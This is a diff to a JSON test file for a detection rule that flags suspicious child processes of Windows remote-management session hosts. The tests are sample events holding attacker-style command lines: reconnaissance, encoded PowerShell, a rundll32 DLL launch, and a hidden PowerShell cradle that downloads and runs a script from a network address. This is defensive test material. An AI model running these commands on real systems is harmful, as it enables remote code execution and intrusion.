@@ -7,7 +7,7 @@
   "tests": 19
  },
  "automaton_sha256": "d4582a0c208857b0e9bae2f85d794044deb43a05e05cd03968017dcaab9fbd3a",
- "digest": "7e50123865d45c363b0e2dd5b6c7e4e58ba6b0d3b59e20810997c033e609e34a",
+ "digest": "988f5a5a11a9cde422ad47e93e6b759d7c895eada8dc1e62ffd55b339c8d9ee7",
  "format": 1,
  "kind": "rule",
  "rule": "T1021.006_wsmprovhost_suspicious_child",
@@ -30,6 +30,69 @@
    },
    "fires": false,
    "name": "nearest event that stays quiet"
+  },
+  {
+   "event": {
+    "CommandLine": "cmd.exe /c whoami /all",
+    "Image": "C:\\Windows\\System32\\cmd.exe",
+    "ParentImage": "C:\\Windows\\System32\\wsmprovhost.exe"
+   },
+   "fires": true,
+   "name": "behaviour The command interpreter under the session host #1"
+  },
+  {
+   "event": {
+    "CommandLine": "cmd.exe /c ipconfig /all",
+    "Image": "C:\\Windows\\System32\\cmd.exe",
+    "ParentImage": "C:\\Windows\\System32\\winrshost.exe"
+   },
+   "fires": true,
+   "name": "behaviour The command interpreter under the session host #2"
+  },
+  {
+   "event": {
+    "CommandLine": "powershell.exe -NoP -NonI -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAu",
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "ParentImage": "C:\\Windows\\System32\\wsmprovhost.exe"
+   },
+   "fires": true,
+   "name": "behaviour PowerShell with an encoded command under the session host #1"
+  },
+  {
+   "event": {
+    "CommandLine": "rundll32.exe C:\\Users\\Public\\upd.dll,Start",
+    "Image": "C:\\Windows\\System32\\rundll32.exe",
+    "ParentImage": "C:\\Windows\\System32\\wsmprovhost.exe"
+   },
+   "fires": true,
+   "name": "behaviour A signed proxy binary under the session host #1"
+  },
+  {
+   "event": {
+    "CommandLine": "whoami.exe /all",
+    "Image": "C:\\Windows\\System32\\whoami.exe",
+    "ParentImage": "C:\\Windows\\System32\\wsmprovhost.exe"
+   },
+   "fires": false,
+   "name": "behaviour Another program under the session host #1"
+  },
+  {
+   "event": {
+    "CommandLine": "C:\\Users\\Public\\agent.exe",
+    "Image": "C:\\Users\\Public\\agent.exe",
+    "ParentImage": "C:\\Windows\\System32\\wsmprovhost.exe"
+   },
+   "fires": false,
+   "name": "behaviour Another program under the session host #2"
+  },
+  {
+   "event": {
+    "CommandLine": "powershell.exe -nop -w hidden -c \"IEX (New-Object Net.WebClient).DownloadString('http://10.0.0.5/s')\"",
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "ParentImage": "C:\\Windows\\System32\\wsmprovhost.exe"
+   },
+   "fires": false,
+   "name": "behaviour PowerShell with its command in the clear #1"
   },
   {
    "event": {
